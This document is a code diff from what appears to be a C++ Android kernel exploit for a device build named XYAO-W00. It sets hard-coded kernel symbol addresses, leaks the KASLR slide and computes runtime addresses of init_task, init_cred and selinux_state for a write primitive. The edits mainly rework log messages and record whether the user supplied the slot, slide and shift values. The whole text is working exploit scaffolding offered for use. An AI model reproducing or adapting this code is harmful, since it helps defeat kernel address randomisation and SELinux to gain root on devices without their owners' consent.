@@ -2,7 +2,7 @@
 #include "tools.h"
 #include "selinux/const.h"
 #include "prim2/prim2.h"
-static Print print("init_addrs");
+static Print print("地址");
 void real_addr() {
     // XYAO-W00 104.2.0.248 镜像 vmlinux-to-elf 恢复的 kallsyms（工作假设：与 4.2.0.251 同布局）
     LINK_DATA_START  = 0xffffffc012f63000UL;
@@ -18,7 +18,7 @@ void real_addr() {
     LINK_TEXTOFF = 0;
     WAITER_IDX = 54;
     STORE_PATH = "/data/local/tmp/erblk";
-    print("已载入 XYAO-W00 104.2.0.248 地址");
+    print.dbg("已载入 XYAO-W00 104.2.0.248 符号基址表");
 }
 
 void init_addrs() {
@@ -27,31 +27,45 @@ void init_addrs() {
         real_addr();
     }
     //选槽
+    bool slot_given = false;
     if (auto sl = getenv("SLOT")) {
         SLOT = std::stoul(sl);
+        slot_given = true;
     }
-    else print("没有给定SLOT，默认=0");
 
     //泄露KASLR偏移
+    bool slide_given = false;
     if (auto s = getenv("SLIDE")) {
         slide = std::stoul(s, nullptr, 16);
-        print("用户给定slide=",s," 跳过KASLR偏移泄露");
-    } else leak_slide();
+        slide_given = true;
+    } else {
+        leak_slide();
+    }
 
     //VICTIM PAYLOAD LOCK WAITER及其布局由写原语方法运行时设置
+    unsigned long shift_all = 0;
     if (auto sa = getenv("SHIFT_ALL")) {
-        unsigned long d = std::stoul(sa, nullptr, 16);
-        LINK_DATA_START += d; LINK_DATA_END += d; LINK_BSS_START += d; LINK_BSS_STOP += d;
-        LINK_INIT_TASK += d; LINK_LOCK_START += d; LINK_TCPMEM_DATA += d; LINK_SYSCTL_TCP_MEM += d;
-        LINK_INIT_CRED += d; LINK_SELINUX_STATE += d; LINK_INIT_THREAD_UNION += d;
-        LINK_UserReserveKbytes_DATA += d; LINK_AdminReserveKbytes_DATA += d;
-        print("SHIFT_ALL: all LINK_* +=", ultohex(d, true));
+        shift_all = std::stoul(sa, nullptr, 16);
+        LINK_DATA_START += shift_all; LINK_DATA_END += shift_all; LINK_BSS_START += shift_all; LINK_BSS_STOP += shift_all;
+        LINK_INIT_TASK += shift_all; LINK_LOCK_START += shift_all; LINK_TCPMEM_DATA += shift_all; LINK_SYSCTL_TCP_MEM += shift_all;
+        LINK_INIT_CRED += shift_all; LINK_SELINUX_STATE += shift_all; LINK_INIT_THREAD_UNION += shift_all;
+        LINK_UserReserveKbytes_DATA += shift_all; LINK_AdminReserveKbytes_DATA += shift_all;
     }
     if (auto sd = getenv("SHIFT_TCPMEM")) {
         LINK_TCPMEM_DATA += std::stoul(sd, nullptr, 16);
-        print("SHIFT_TCPMEM: LINK_TCPMEM_DATA=", ultohex(LINK_TCPMEM_DATA, true));
+        print("自定义偏移: LINK_TCPMEM_DATA=", ultohex(LINK_TCPMEM_DATA, true));
     }
     INIT_TASK = LINK_INIT_TASK + slide;    // &init_task
+
+    if (!getenv("LEAK_ONLY")) {
+        print("目标基线=XYAO-W00 (4.2.0.251) | SLIDE=", ultohex(slide, true),
+              (slide_given ? " (用户传入)" : " (KASLR实时推算)"),
+              " | SLOT=", SLOT, (slot_given ? "" : " (默认)"),
+              " | SHIFT_ALL=+", ultohex(shift_all, true));
+        print.dbg("运行时关键符号: init_task=", ultohex(INIT_TASK, true),
+                  " selinux_state=", ultohex(LINK_SELINUX_STATE + slide, true),
+                  " slot_base=", ultohex(LINK_LOCK_START + slide, true));
+    }
 
     static_assert(std::atomic<int>::is_always_lock_free);
     static_assert(std::atomic<bool>::is_always_lock_free);
